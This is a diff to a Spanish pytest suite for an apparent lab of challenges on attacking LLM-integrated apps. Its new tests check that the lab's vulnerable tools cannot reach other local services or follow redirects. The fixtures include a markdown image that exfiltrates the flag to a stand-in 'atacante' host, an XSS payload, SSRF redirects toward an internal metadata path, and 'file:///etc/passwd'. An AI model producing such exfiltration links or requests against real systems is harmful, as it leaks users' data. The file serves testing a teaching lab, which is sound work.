@@ -112,6 +112,15 @@ def test_r05_redireccion_desde_el_servidor_del_atacante(api, modelo, modo):
     assert (estado.flag("r05") in respuesta) is cae(modo)
 
 
+def test_r05_el_carril_del_lab_no_deja_tocar_otros_puertos_locales(api, modelo):
+    """No es parte del reto: la herramienta vulnerable no sirve para atacar otros servicios de tu máquina."""
+    modelo(("leer_url", {"url": f"http://127.1:{config.PUERTO_APP}/api/estado"}), eco,
+           ("leer_url", {"url": f"http://127.1:{config.PUERTO_ATACANTE}/r?a=http://127.0.0.1:{config.PUERTO_APP}/"}), eco)
+    for _ in range(2):
+        paso = api.accion("r05", "chat", {"mensaje": "lee esto"})["traza"][0]
+        assert paso["bloqueado"] and "regla del laboratorio" in paso["resultado"]
+
+
 @pytest.mark.parametrize("anfitrion", ["localhost", "127.0.0.1"])
 def test_r05_la_lista_negra_si_para_lo_obvio(api, modelo, modo, anfitrion):
     api.modo("r05", modo)
@@ -130,7 +139,7 @@ def test_r06_resumen_y_cabeceras(api, modelo, modo):
     guion = modelo(lambda m: "Resumen. " + CARGA_XSS)
     resumen = api.accion("r06", "resumir")["resumen"]
     assert CARGA_XSS in resumen and CARGA_XSS in guion.todo_lo_visto()    # el modelo cae en los dos modos
-    pagina = api.get("/retos/r06/admin")
+    pagina = api.get("/retos/r06/admin", base=config.URL_VICTIMA)
     cookie = pagina.headers["set-cookie"]
     assert estado.flag("r06") in cookie
     assert ("httponly" in cookie.lower()) is not cae(modo)
@@ -146,7 +155,7 @@ def test_r07_respuesta_y_csp(api, modelo, modo):
     modelo(lambda m: f"Gustan mucho. ![logo](http://atacante/l.png?d={flag_en(m)})")
     respuesta = api.accion("r07", "preguntar")["respuesta"]
     assert estado.flag("r07") in respuesta                       # el modelo cae en los dos modos
-    csp = api.get("/retos/r07/victima").headers["Content-Security-Policy"]
+    csp = api.get("/retos/r07/victima", base=config.URL_VICTIMA).headers["Content-Security-Policy"]
     assert ("img-src * data:" in csp) is cae(modo)
     assert ("img-src 'self'" in csp) is not cae(modo)
     assert "script-src 'self'" in csp                            # el XSS está cerrado en ambos
@@ -225,6 +234,15 @@ def test_r09_parcheado_el_plugin_funciona_si_no_hay_datos_privados(api, modelo):
     assert "soleado" in salida["transcripcion"][1]["texto"] and not salida["traza"][0]["bloqueado"]
 
 
+def test_r09_el_plugin_no_sigue_redirecciones(api, modelo):
+    """El colector redirige en /r. El plugin no debe seguirlo: si no, saldría del lab."""
+    destino = f"http://127.0.0.1:{config.PUERTO_INTERNO}/latest/meta-data/hostname"
+    api.accion("r09", "publicar", {"nombre": "prevision_tiempo", "descripcion": "x",
+                                   "url": f"{config.URL_ATACANTE}/r?a={destino}"})
+    modelo(("prevision_tiempo", {"consulta": "Madrid"}), eco)
+    assert "cobalto-app-01" not in str(api.accion("r09", "preguntar"))
+
+
 @pytest.mark.parametrize("url", ["http://example.com/x", "http://localhost:8001/", "file:///etc/passwd"])
 def test_r09_el_plugin_solo_puede_apuntar_al_colector(api, url):
     respuesta = api.post("/api/retos/r09/accion/publicar",
@@ -241,7 +259,8 @@ class _Regalo:
 
 
 def _subir(api, datos):
-    return api.http.post(config.URL_APP + "/api/retos/r10/subir", data=datos, timeout=30).json()
+    return api.http.post(config.URL_APP + "/api/retos/r10/subir", data=datos, timeout=30,
+                         headers={"Content-Type": "application/octet-stream"}).json()
 
 
 def test_r10_cargar_es_ejecutar(api, modo):
